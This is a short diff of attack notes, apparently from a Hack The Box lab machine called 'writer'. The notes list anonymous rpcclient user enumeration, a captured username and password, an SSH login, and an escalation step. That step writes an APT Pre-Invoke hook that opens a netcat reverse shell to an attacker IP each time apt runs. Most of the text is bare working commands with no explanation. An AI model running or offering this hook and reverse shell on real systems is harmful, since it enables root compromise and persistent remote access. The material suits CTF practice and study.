@@ -1,0 +1,7 @@
+rpcclient -U "" -N writer.htb
+$> enumdomusers
+user: kyle
+password: marcoantonio
+
+ssh -i id_rsajohn@writer.htb
+echo 'APT::Update::Pre-Invoke: {"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.165 4554 >tmp/f"};' > /etc/apt/apt.conf.d/shell
